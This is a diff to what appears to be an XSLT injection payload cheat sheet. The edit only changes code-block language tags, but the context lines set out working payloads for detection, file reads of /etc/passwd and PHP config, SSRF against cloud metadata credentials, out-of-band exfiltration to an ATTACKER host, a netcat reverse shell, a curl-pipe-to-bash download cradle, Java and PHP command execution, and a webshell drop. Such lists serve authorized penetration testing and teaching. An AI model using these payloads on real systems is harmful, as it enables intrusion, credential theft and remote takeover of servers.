@@ -40,19 +40,19 @@ XSLT injection occurs when input changes an XSLT stylesheet or an XPath expressi
 <summary>Detection &amp; Probing</summary>
 
 {% code title="Reflected stylesheet/template contexts; first thing to try" overflow="wrap" %}
-```text
+```xml
 <xsl:value-of select="1+1"/>
 ```
 {% endcode %}
 
 {% code title="When 1+1 could plausibly appear in normal output" overflow="wrap" %}
-```text
+```xml
 <xsl:value-of select="concat('inj','ected')"/>
 ```
 {% endcode %}
 
 {% code title="Blind detection — invert with 1=2 to confirm the conditional actually executes" overflow="wrap" %}
-```text
+```xml
 <xsl:if test="1=1">VULNERABLE</xsl:if>
 ```
 {% endcode %}
@@ -64,19 +64,19 @@ XSLT injection occurs when input changes an XSLT stylesheet or an XPath expressi
 {% endcode %}
 
 {% code title="Blind detection; terminate=yes makes the abort observable" overflow="wrap" %}
-```text
+```xml
 <xsl:message terminate="yes">probe</xsl:message>
 ```
 {% endcode %}
 
 {% code title="Capability fingerprinting after basic injection is confirmed" overflow="wrap" %}
-```text
+```xml
 <xsl:value-of select="unparsed-entity-uri('x')"/>
 ```
 {% endcode %}
 
 {% code title="Distinguishes full XSLT processors from bare XPath evaluators" overflow="wrap" %}
-```text
+```xml
 <xsl:value-of select="format-number(1,'#')"/>
 ```
 {% endcode %}
@@ -88,49 +88,49 @@ XSLT injection occurs when input changes an XSLT stylesheet or an XPath expressi
 <summary>Version &amp; Environment Disclosure</summary>
 
 {% code title="Standard property in all processors — start here" overflow="wrap" %}
-```text
+```xml
 <xsl:value-of select="system-property('xsl:version')"/>
 ```
 {% endcode %}
 
 {% code title="Critical: vendor decides which RCE/extension payloads will work" overflow="wrap" %}
-```text
+```xml
 <xsl:value-of select="system-property('xsl:vendor')"/>
 ```
 {% endcode %}
 
 {% code title="Tie-breaker when the vendor string is ambiguous" overflow="wrap" %}
-```text
+```xml
 <xsl:value-of select="system-property('xsl:vendor-url')"/>
 ```
 {% endcode %}
 
 {% code title="Saxon — HE vs PE/EE gates the Java-reflection RCE path" overflow="wrap" %}
-```text
+```xml
 <xsl:value-of select="system-property('xsl:product-name')"/>
 ```
 {% endcode %}
 
 {% code title="Saxon — version-to-CVE mapping and default extension behaviour" overflow="wrap" %}
-```text
+```xml
 <xsl:value-of select="system-property('xsl:product-version')"/>
 ```
 {% endcode %}
 
 {% code title="Java backends only; non-Java engines return empty" overflow="wrap" %}
-```text
+```xml
 <xsl:value-of select="system-property('java.version')"/>
 ```
 {% endcode %}
 
 {% code title="Java backends — path discovery for follow-on file ops" overflow="wrap" %}
-```text
+```xml
 <xsl:value-of select="system-property('user.dir')"/>
 ```
 {% endcode %}
 
 {% code title="PHP/libxslt with XSLTProcessor::registerPHPFunctions() enabled" overflow="wrap" %}
-```text
+```xml
 <xsl:value-of select="php:function('phpversion')"/>
 ```
 {% endcode %}
@@ -142,43 +142,43 @@ XSLT injection occurs when input changes an XSLT stylesheet or an XPath expressi
 <summary>Local File Read</summary>
 
 {% code title="Saxon / any XSLT 2.0+ processor; cleanest 2.0 file-read" overflow="wrap" %}
-```text
+```xml
 <xsl:value-of select="unparsed-text('/etc/passwd')"/>
 ```
 {% endcode %}
 
 {% code title="XSLT 2.0+; use file:// when bare paths are rejected" overflow="wrap" %}
-```text
+```xml
 <xsl:value-of select="unparsed-text('file:///etc/passwd')"/>
 ```
 {% endcode %}
 
 {% code title="document() expects parseable XML — best for config/XML files" overflow="wrap" %}
-```text
+```xml
 <xsl:copy-of select="document('/etc/passwd')"/>
 ```
 {% endcode %}
 
 {% code title="PHP libxslt with PHP functions registered" overflow="wrap" %}
-```text
+```xml
 <xsl:value-of select="php:function('file_get_contents','/etc/passwd')"/>
 ```
 {% endcode %}
 
 {% code title="PHP libxslt — exfil PHP source safely via php:// filter" overflow="wrap" %}
-```text
+```xml
 <xsl:value-of select="php:function('file_get_contents','php://filter/convert.base64-encode/resource=/var/www/html/config.php')"/>
 ```
 {% endcode %}
 
 {% code title="Use when output escaping corrupts the leaked file content" overflow="wrap" %}
-```text
+```xml
 <xsl:value-of select="document('file:///etc/passwd')" disable-output-escaping="yes"/>
 ```
 {% endcode %}
 
 {% code title="Filter evasion when copy-of/value-of of the root is blocked" overflow="wrap" %}
-```text
+```xml
 <xsl:for-each select="document('file:///etc/passwd')//*"><xsl:value-of select="."/></xsl:for-each>
 ```
 {% endcode %}
@@ -190,43 +190,43 @@ XSLT injection occurs when input changes an XSLT stylesheet or an XPath expressi
 <summary>SSRF &amp; Out-of-Band</summary>
 
 {% code title="Cloud metadata theft — IMDSv1 hosts; in-band response" overflow="wrap" %}
-```text
+```xml
 <xsl:value-of select="document('http://169.254.169.254/latest/meta-data/iam/security-credentials/')"/>
 ```
 {% endcode %}
 
 {% code title="Internal service access / SSRF pivot" overflow="wrap" %}
-```text
+```xml
 <xsl:value-of select="document('http://127.0.0.1:8080/admin')"/>
 ```
 {% endcode %}
 
 {% code title="Blind detection of outbound network capability" overflow="wrap" %}
-```text
+```xml
 <xsl:value-of select="document('http://ATTACKER/canary')"/>
 ```
 {% endcode %}
 
 {% code title="Saxon/XSLT 2.0 — blind file read via OOB callback" overflow="wrap" %}
-```text
+```xml
 <xsl:value-of select="document(concat('http://ATTACKER/?d=',encode-for-uri(unparsed-text('/etc/hostname'))))"/>
 ```
 {% endcode %}
 
 {% code title="XSLT 2.0+; document()-restricted environments" overflow="wrap" %}
-```text
+```xml
 <xsl:value-of select="unparsed-text('http://ATTACKER/x')"/>
 ```
 {% endcode %}
 
 {% code title="PHP libxslt — SSRF with wrapper/protocol flexibility" overflow="wrap" %}
-```text
+```xml
 <xsl:value-of select="php:function('file_get_contents','http://169.254.169.254/latest/meta-data/')"/>
 ```
 {% endcode %}
 
 {% code title="Internal port scan via connect-success oracle" overflow="wrap" %}
-```text
+```xml
 <xsl:value-of select="document('http://ATTACKER:80/')" xmlns:exsl="http://exslt.org/common"/>
 ```
 {% endcode %}
@@ -238,43 +238,43 @@ XSLT injection occurs when input changes an XSLT stylesheet or an XPath expressi
 <summary>RCE — Java (Xalan / Saxon)</summary>
 
 {% code title="Apache Xalan-J with Java extensions enabled (default in many setups)" overflow="wrap" %}
-```text
+```xml
 <xsl:value-of xmlns:rt="http://xml.apache.org/xalan/java/java.lang.Runtime" xmlns:ob="http://xml.apache.org/xalan/java/java.lang.Object" select="rt:exec(rt:getRuntime(),'id')"/>
 ```
 {% endcode %}
 
 {% code title="Xalan-J — reverse shell; have a listener ready (nc -lvnp 4444)" overflow="wrap" %}
-```text
+```xml
 <xsl:variable name="rtobj" select="rt:getRuntime()" xmlns:rt="http://xml.apache.org/xalan/java/java.lang.Runtime"/><xsl:variable name="proc" select="rt:exec($rtobj,'nc ATTACKER 4444 -e /bin/sh')" xmlns:rt="http://xml.apache.org/xalan/java/java.lang.Runtime"/><xsl:value-of select="$proc"/>
 ```
 {% endcode %}
 
 {% code title="Xalan-J — ProcessBuilder variant; cleaner arg handling + filter evasion" overflow="wrap" %}
-```text
+```xml
 <xsl:value-of xmlns:pb="http://xml.apache.org/xalan/java/java.lang.ProcessBuilder" select="pb:start(pb:new('/bin/sh','-c','id'))"/>
 ```
 {% endcode %}
 
 {% code title="Xalan-J — compact static-call namespace form" overflow="wrap" %}
-```text
+```xml
 <xsl:value-of xmlns:scr="http://xml.apache.org/xalan/java" select="scr:java.lang.Runtime.getRuntime().exec('id')"/>
 ```
 {% endcode %}
 
 {% code title="Xalan-J — arbitrary file write -&gt; webshell drop" overflow="wrap" %}
-```text
+```xml
 <xsl:value-of select="FileWriter:new('/var/www/html/sh.jsp')" xmlns:FileWriter="http://xml.apache.org/xalan/java/java.io.FileWriter"/>
 ```
 {% endcode %}
 
 {% code title="Saxon PE/EE with reflexive extension functions; not Saxon HE" overflow="wrap" %}
-```text
+```xml
 <xsl:value-of select="saxon:eval(saxon:expression('Runtime.getRuntime().exec(\"id\")'))" xmlns:saxon="http://saxon.sf.net/"/>
 ```
 {% endcode %}
 
 {% code title="Saxon — pre-RCE confirmation step" overflow="wrap" %}
-```text
+```xml
 <xsl:value-of xmlns:rt="http://saxon.sf.net/java-type" select="system-property('xsl:vendor')"/>
 ```
 {% endcode %}
@@ -286,19 +286,19 @@ XSLT injection occurs when input changes an XSLT stylesheet or an XPath expressi
 <summary>RCE — PHP &amp; .NET / EXSLT</summary>
 
 {% code title="PHP libxslt with unrestricted registerPHPFunctions()" overflow="wrap" %}
-```text
+```xml
 <xsl:value-of select="php:function('system','id')"/>
 ```
 {% endcode %}
 
 {% code title="PHP libxslt — reverse shell via download-cradle" overflow="wrap" %}
-```text
+```xml
 <xsl:value-of select="php:function('passthru','curl http://ATTACKER/s|bash')"/>
 ```
 {% endcode %}
 
 {% code title="PHP libxslt — when php:function output is empty/non-string" overflow="wrap" %}
-```text
+```xml
 <xsl:value-of select="php:functionString('shell_exec','id')"/>
 ```
 {% endcode %}
@@ -310,19 +310,19 @@ XSLT injection occurs when input changes an XSLT stylesheet or an XPath expressi
 {% endcode %}
 
 {% code title=".NET — call the injected/registered script method" overflow="wrap" %}
-```text
+```xml
 <xsl:value-of select="user:Run()" xmlns:user="urn:my-scripts"/>
 ```
 {% endcode %}
 
 {% code title="EXSLT-enabled engines — gateway to dyn:evaluate expansion" overflow="wrap" %}
-```text
+```xml
 <xsl:value-of select="exsl:node-set(...)" xmlns:exsl="http://exslt.org/common"/>
 ```
 {% endcode %}
 
 {% code title="EXSLT dynamic module — dynamic XPath for filter evasion" overflow="wrap" %}
-```text
+```xml
 <xsl:value-of select="dyn:evaluate('system-property(\'xsl:vendor\')')" xmlns:dyn="http://exslt.org/dynamic"/>
 ```
 {% endcode %}
